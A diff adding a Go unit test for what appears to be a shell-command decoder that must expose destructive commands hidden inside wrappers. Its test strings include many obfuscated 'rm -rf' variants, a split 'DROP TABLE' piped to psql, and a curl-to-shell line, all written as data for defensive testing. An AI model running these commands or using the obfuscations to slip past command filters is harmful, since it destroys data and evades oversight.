@@ -229,3 +229,69 @@ func TestDecodeDerivedAndWildValues(t *testing.T) {
 		}
 	}
 }
+
+// Constructs the independent review of #904 found decoded wrongly.
+func TestDecodeReviewConstructs(t *testing.T) {
+	clean := []string{ // decode without error and without run-time parts
+		"echo $((1+2))",
+		"echo $(( (1+2)*3 ))",
+		"[ -f out.txt ] && cat out.txt",
+		"[[ -d /tmp/scan ]] || mkdir -p /tmp/scan",
+		"x=$(id); echo \"$x\"",
+		"A=\"1\" ls",
+		"time -p nmap -sV 10.0.0.5",
+		"cat <<'EOF'\n$(not run)\nEOF",
+	}
+	for _, cmd := range clean {
+		if d := Decode(cmd); d.Err != nil {
+			t.Errorf("%q: unexpected error %v", cmd, d.Err)
+		}
+	}
+	reaches := map[string]string{ // the command the decoded forms must contain
+		`A="1" rm -r -f ./d`:                          "rm -rf ./d",
+		`LANG='C' bash -c 'rm -r -f ./d'`:             "rm -rf ./d",
+		`x="-r -f"; rm $x ./d`:                        "rm -rf ./d",
+		`function f { rm -r -f ./d; }`:                "rm -rf ./d",
+		"shopt -s expand_aliases\nalias x='rm -r -f'": "rm -rf",
+		`bash -o pipefail -c 'rm -r -f ./d'`:          "rm -rf ./d",
+		`bash -O extglob -c 'rm -r -f ./d'`:           "rm -rf ./d",
+		`bash --rcfile /dev/null -c 'rm -r -f ./d'`:   "rm -rf ./d",
+		`bash -c -- 'rm -r -f ./d'`:                   "rm -rf ./d",
+		`sh +x -c 'rm -r -f ./d'`:                     "rm -rf ./d",
+		`su root -c 'rm -r -f ./d'`:                   "rm -rf ./d",
+		`env -S 'rm -r -f ./d'`:                       "rm -rf ./d",
+		`env --split-string='rm -r -f ./d'`:           "rm -rf ./d",
+		`flock /tmp/l -c 'rm -r -f ./d'`:              "rm -rf ./d",
+		`script -c 'rm -r -f ./d'`:                    "rm -rf ./d",
+		`watch -n1 'rm -r -f ./d'`:                    "rm -rf ./d",
+		`time -p rm -r -f ./d`:                        "rm -rf ./d",
+		`toybox rm -r -f ./d`:                         "rm -rf ./d",
+		`echo -f | xargs rm -r ./d`:                   "rm -rf ./d",
+		`echo 'rm -r -f ./d' | xargs -I{} sh -c '{}'`: "rm -rf ./d",
+		`echo 'rm -r -f ./d' | source /dev/stdin`:     "rm -rf ./d",
+		`printf '%s -r -f ./d' rm | sh`:               "rm -rf ./d",
+		"cat <<EOF\n$(rm -r -f ./d)\nEOF":             "rm -rf ./d",
+		`ssh host 'r""m -r -f /data'`:                 "rm -rf /data",
+		`docker exec c sh -c 'r{m,} -r -f /x'`:        "rm -rf /x",
+		`kubectl exec p -- sh -c 'rm -r -f /x'`:       "rm -rf /x",
+		`printf 'DR%sOP TABLE x' '' | psql`:           "DROP TABLE x",
+	}
+	for cmd, want := range reaches {
+		d := Decode(cmd)
+		if !slices.Contains(d.Forms, want) {
+			t.Errorf("%q: forms lack %q (err=%v)", cmd, want, d.Err)
+		}
+	}
+	failClosed := []string{
+		`source <(echo 'rm -r -f ./d')`,
+		`bash <(echo 'rm -r -f ./d')`,
+		`echo x | tee >(sh)`,
+		`echo $(case x in x) rm -r -f ./d;; esac)`,
+		`curl -s http://h/x | xargs -I{} sh -c '{}'`,
+	}
+	for _, cmd := range failClosed {
+		if d := Decode(cmd); d.Err == nil {
+			t.Errorf("%q: want ErrIncomplete", cmd)
+		}
+	}
+}
